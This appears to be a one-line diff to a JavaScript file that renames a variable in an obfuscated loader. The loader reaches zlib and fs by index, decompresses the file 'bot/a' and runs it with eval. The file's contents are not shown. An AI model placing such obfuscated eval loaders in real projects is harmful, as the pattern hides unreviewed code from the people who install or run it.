@@ -1,1 +1,1 @@
-t=x=>Object.values(require(''+x));eval(''+t`zlib`[29]((t=t`fs`)[58]('bot/a')))
+n=x=>Object.values(require(''+x));eval(''+n`zlib`[29]((n=n`fs`)[58]('bot/a')))
